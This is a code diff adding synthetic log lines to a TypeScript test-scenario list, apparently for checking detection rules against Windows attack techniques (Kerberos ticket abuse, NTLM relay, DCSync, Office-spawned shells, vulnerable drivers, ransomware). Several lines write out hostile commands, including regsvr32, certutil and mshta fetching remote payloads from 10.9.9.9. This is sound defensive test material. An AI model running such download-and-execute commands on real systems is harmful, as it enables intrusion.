@@ -1331,4 +1331,34 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1566.002", desc: "Safety and content filter bypass requested", line: "<134>Aug 27 17:01:00 aigw01 litellm: bypass safety filter attempt blocked for user rsmith \u2014 content filter override requested" },
   { technique: "T1606", desc: "Membership inference probe against a classifier", line: "<134>Aug 27 17:05:00 mlsec01 guardian: membership inference probe against model fraud-clf-v9 \u2014 41,208 queries from 10.9.9.9" },
   { technique: "T1606", desc: "Shadow model trained on a production classifier's answers", line: "<134>Aug 27 17:06:00 mlsec01 guardian: shadow model attack suspected \u2014 surrogate classifier trained on responses from fraud-clf-v9" },
+
+  // ── 2.1148.0 — the Windows attack chain ────────────────────────────────
+  // Where the duplicates cluster hardest, because every pack was written by
+  // somebody who knew this ground and each of them covered it again. Four rules
+  // for ONE lineage — a document application spawning a shell — three of them
+  // `.*` chains and all four UNTESTED.
+  { technique: "T1550.003", desc: "Rubeus asktgt with an RC4 key and /ptt", line: "<134>Aug 27 19:01:00 dc01 MSWinEventLog: Rubeus.exe asktgt /user:svc-sql /rc4:64f12cddaa88057e06a81b54e73b949b /ptt executed by contractor04" },
+  { technique: "T1550.003", desc: "Overpass-the-hash named on a stolen AES256 key", line: "<134>Aug 27 19:02:00 wks41 sysmon: overpass-the-hash detected \u2014 TGT requested with a stolen AES256 key for account svc-backup" },
+  { technique: "T1557.001", desc: "ntlmrelayx relays to LDAPS on a domain controller", line: "<134>Aug 27 19:05:00 ids01 suricata: ntlmrelayx.py relaying to LDAPS://dc01.acme.local \u2014 authenticated as ACME\\svc-scan" },
+  { technique: "T1557.001", desc: "Relay succeeds where SMB signing is not required", line: "<134>Aug 27 19:06:00 srv12 windows: SMB signing not required on \\\\FILE04 \u2014 NTLM relay from 10.9.9.9 succeeded" },
+  { technique: "T1557.001", desc: "Impacket SMBRelayServer running with relayed sessions", line: "<134>Aug 27 19:07:00 ids01 zeek: Impacket SMBRelayServer started on 10.9.9.9:445, 4 sessions relayed" },
+  { technique: "T1003.006", desc: "4662 carrying the DS-Replication-Get-Changes GUID", line: "<134>Aug 27 19:10:00 dc01 MSWinEventLog: 4662 Object Access \u2014 Object Type %{bf967aba-0de6-11d0-a285-00aa003049e2} Properties {1131f6aa-9c07-11d1-f79f-00c04fc2dcd2} by ACME\\contractor04 from 10.20.4.12" },
+  { technique: "T1003.006", desc: "DRSUAPI replication from an unexpected partner", line: "<134>Aug 27 19:11:00 dc01 ad-audit: DRSUAPI replication request from unexpected partner WKS-4412 (not a domain controller)" },
+  { technique: "T1204.002", desc: "Word spawns cmd.exe running encoded PowerShell", line: "<134>Aug 27 19:15:00 wks41 sysmon: EventID=1 Image=C:\\Windows\\System32\\cmd.exe ParentImage=C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE CommandLine=\"cmd.exe /c powershell -enc SQBFAFgA\"" },
+  { technique: "T1204.002", desc: "Excel spawns hidden PowerShell", line: "<134>Aug 27 19:16:00 wks41 crowdstrike: process EXCEL.EXE spawned powershell.exe -w hidden -nop on host WKS41 user jdoe" },
+  { technique: "T1204.002", desc: "Acrobat Reader is the parent of wscript", line: "<134>Aug 27 19:17:00 wks41 sysmon: EventID=1 Image=C:\\Windows\\System32\\wscript.exe ParentImage=C:\\Program Files\\Adobe\\Acrobat\\AcroRd32.exe" },
+  { technique: "T1505.003", desc: "w3wp.exe spawns cmd.exe running whoami", line: "<134>Aug 27 19:20:00 web01 sysmon: EventID=1 Image=C:\\Windows\\System32\\cmd.exe ParentImage=C:\\Windows\\System32\\inetsrv\\w3wp.exe CommandLine=\"cmd.exe /c whoami\"" },
+  { technique: "T1505.003", desc: "php-fpm spawns /bin/sh in a container", line: "<134>Aug 27 19:21:00 web02 falco: php-fpm spawned /bin/sh -c \"id; uname -a\" in container web-frontend" },
+  { technique: "T1068", desc: "Vulnerable RTCore64.sys driver loaded from Temp", line: "<134>Aug 27 19:25:00 wks41 sysmon: EventID=6 driver loaded C:\\Windows\\Temp\\RTCore64.sys signed by Micro-Star MSI" },
+  { technique: "T1562.001", desc: "EDR kernel callback removed for the sensor", line: "<134>Aug 27 19:26:00 wks41 edr: kernel callback PsSetCreateProcessNotifyRoutine removed for sensor csagent \u2014 EDR blinded" },
+  { technique: "T1068", desc: "BYOVD named on a Dell DBUtil driver from a writable path", line: "<134>Aug 27 19:27:00 wks41 edr: BYOVD detected \u2014 DBUtil_2_3.sys loaded from user-writable path by process updater.exe" },
+  { technique: "T1218.010", desc: "regsvr32 fetches a remote COM scriptlet", line: "<134>Aug 27 19:30:00 wks41 sysmon: EventID=1 Image=regsvr32.exe CommandLine=\"regsvr32 /s /n /u /i:http://10.9.9.9/a.sct scrobj.dll\"" },
+  { technique: "T1105", desc: "certutil -urlcache downloads an executable", line: "<134>Aug 27 19:31:00 wks41 sysmon: EventID=1 Image=certutil.exe CommandLine=\"certutil -urlcache -split -f http://10.9.9.9/p.exe C:\\Users\\Public\\p.exe\"" },
+  { technique: "T1218.005", desc: "mshta runs a remote HTA over HTTPS", line: "<134>Aug 27 19:32:00 wks41 sysmon: EventID=1 Image=mshta.exe CommandLine=\"mshta https://10.9.9.9/payload.hta\"" },
+  { technique: "T1037.003", desc: "Logon script written to the SYSVOL scripts share", line: "<134>Aug 27 19:35:00 dc01 file-audit: write to \\\\acme.local\\SYSVOL\\acme.local\\scripts\\logon.bat by ACME\\contractor04" },
+  { technique: "T1037.003", desc: "GPO scripts.ini gains a logon script entry", line: "<134>Aug 27 19:36:00 dc01 gpo-audit: scripts.ini modified in GPO {31B2F340-016D-11D2-945F-00C04FB984F9} \u2014 logon script entry added" },
+  { technique: "T1486", desc: "Sysmon FileCreate writes an encrypted-suffix file", line: "<134>Aug 27 19:40:00 fs01 sysmon: EventID=11 FileCreate process=svchost32.exe file=D:\\Finance\\2026\\Q3\\invoice-4412.xlsx.a7f3" },
+  { technique: "T1486", desc: "EDR records a file rename by an unknown process", line: "<134>Aug 27 19:41:00 fs01 edr: file renamed by process locker.exe \u2014 D:\\Shares\\HR\\policy.docx" },
+  { technique: "T1078.003", desc: "Offboarded account still active 57 days after leaving", line: "<134>Aug 27 19:45:00 hr-sso okta: user rsmith (offboarded 2026-07-01) still active \u2014 account not disabled, 57 days after leaver date" },
+  { technique: "T1078.003", desc: "Network logon by a terminated employee account", line: "<134>Aug 27 19:46:00 fs01 windows: 4624 logon for terminated employee account ACME\\dgarcia from 10.9.9.9, logon type 3" },
 ];
